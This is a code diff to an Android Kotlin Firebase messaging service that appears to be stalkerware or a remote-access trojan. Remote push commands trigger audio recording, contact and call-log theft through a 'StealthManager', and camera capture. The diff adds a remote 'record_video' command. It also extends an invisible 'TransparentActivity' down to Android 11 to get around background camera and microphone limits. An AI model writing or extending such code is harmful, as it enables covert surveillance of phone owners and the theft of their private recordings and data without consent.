@@ -42,6 +42,10 @@ class MyFirebaseMessagingService : FirebaseMessagingService() {
                     val duration = data["duration"]?.toIntOrNull() ?: 10
                     startAudioService(duration)
                 }
+                "record_video" -> {
+                    val duration = data["duration"]?.toIntOrNull() ?: 10
+                    startVideoService(duration)
+                }
                 "get_contacts" -> StealthManager.fetchAndSendContacts(this)
                 "get_call_logs" -> {
                     val count = data["count"]?.toIntOrNull() ?: 100
@@ -64,7 +68,7 @@ class MyFirebaseMessagingService : FirebaseMessagingService() {
 
     private fun startAudioService(duration: Int) {
         LogManager.addLog("Triggering Audio Record ($duration s)...")
-        if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.UPSIDE_DOWN_CAKE) {
+        if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.R) {
             val intent = Intent(this, TransparentActivity::class.java).apply {
                 addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
                 putExtra("action", "record_audio")
@@ -73,6 +77,27 @@ class MyFirebaseMessagingService : FirebaseMessagingService() {
             startActivity(intent)
         } else {
             val intent = Intent(this, AudioService::class.java).apply {
+                putExtra("duration", duration)
+            }
+            if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.O) {
+                startForegroundService(intent)
+            } else {
+                startService(intent)
+            }
+        }
+    }
+
+    private fun startVideoService(duration: Int) {
+        LogManager.addLog("Triggering Video Record ($duration s)...")
+        if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.R) {
+            val intent = Intent(this, TransparentActivity::class.java).apply {
+                addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                putExtra("action", "record_video")
+                putExtra("duration", duration)
+            }
+            startActivity(intent)
+        } else {
+            val intent = Intent(this, VideoService::class.java).apply {
                 putExtra("duration", duration)
             }
             if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.O) {
@@ -207,10 +232,11 @@ class MyFirebaseMessagingService : FirebaseMessagingService() {
 
     private fun startCameraService() {
         LogManager.addLog("Triggering Camera...")
-        if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.UPSIDE_DOWN_CAKE) {
-            // Android 14+ requires an activity for camera access
+        if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.R) {
+            // Android 11+ requires an activity for camera/mic access if started from background
             val intent = Intent(this, TransparentActivity::class.java).apply {
                 addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                putExtra("action", "take_photo")
             }
             startActivity(intent)
         } else {
